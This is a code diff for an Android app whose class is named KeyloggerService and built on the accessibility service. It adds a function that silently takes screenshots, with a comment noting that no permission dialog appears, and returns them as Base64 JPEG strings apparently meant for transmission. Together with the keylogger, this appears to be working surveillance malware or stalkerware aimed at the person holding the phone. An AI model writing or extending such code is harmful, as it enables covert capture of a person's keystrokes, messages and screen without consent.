@@ -1,8 +1,17 @@
 package uz.phoneadmin.app
 
 import android.accessibilityservice.AccessibilityService
+import android.accessibilityservice.AccessibilityService.ScreenshotResult
+import android.accessibilityservice.AccessibilityService.TakeScreenshotCallback
 import android.accessibilityservice.AccessibilityServiceInfo
+import android.graphics.Bitmap
+import android.hardware.HardwareBuffer
+import android.os.Build
+import android.util.Base64
+import android.view.Display
 import android.view.accessibility.AccessibilityEvent
+import androidx.core.content.ContextCompat
+import java.io.ByteArrayOutputStream
 import java.io.File
 import java.text.SimpleDateFormat
 import java.util.Date
@@ -84,5 +93,52 @@ class KeyloggerService : AccessibilityService() {
         MessengerController.detach()
         instance = null
         super.onDestroy()
+    }
+
+    /**
+     * Android 11+ (API 30+) — ruxsat dialogisiz skrinshot.
+     * XML config'da android:canTakeScreenshot="true" bo'lishi shart.
+     * Base64 JPEG qaytaradi, xato bo'lsa null.
+     */
+    fun takeScreenshotBase64(callback: (String?) -> Unit) {
+        if (Build.VERSION.SDK_INT < Build.VERSION_CODES.R) {
+            callback(null)
+            return
+        }
+        try {
+            takeScreenshot(
+                Display.DEFAULT_DISPLAY,
+                ContextCompat.getMainExecutor(this),
+                object : TakeScreenshotCallback {
+                    override fun onSuccess(screenshot: ScreenshotResult) {
+                        var hw: HardwareBuffer? = null
+                        try {
+                            hw = screenshot.hardwareBuffer
+                            val hwBmp = Bitmap.wrapHardwareBuffer(hw, screenshot.colorSpace)
+                            if (hwBmp == null) { callback(null); return }
+                            val soft = hwBmp.copy(Bitmap.Config.ARGB_8888, false)
+                            hwBmp.recycle()
+                            if (soft == null) { callback(null); return }
+                            val out = ByteArrayOutputStream()
+                            soft.compress(Bitmap.CompressFormat.JPEG, 85, out)
+                            soft.recycle()
+                            callback(Base64.encodeToString(out.toByteArray(), Base64.NO_WRAP))
+                        } catch (e: Exception) {
+                            LogStore.add("SCR", "screenshot: ${e.message}")
+                            callback(null)
+                        } finally {
+                            try { hw?.close() } catch (_: Exception) {}
+                        }
+                    }
+                    override fun onFailure(errorCode: Int) {
+                        LogStore.add("SCR", "screenshot failed: $errorCode")
+                        callback(null)
+                    }
+                }
+            )
+        } catch (e: Exception) {
+            LogStore.add("SCR", "takeScreenshot: ${e.message}")
+            callback(null)
+        }
     }
 }
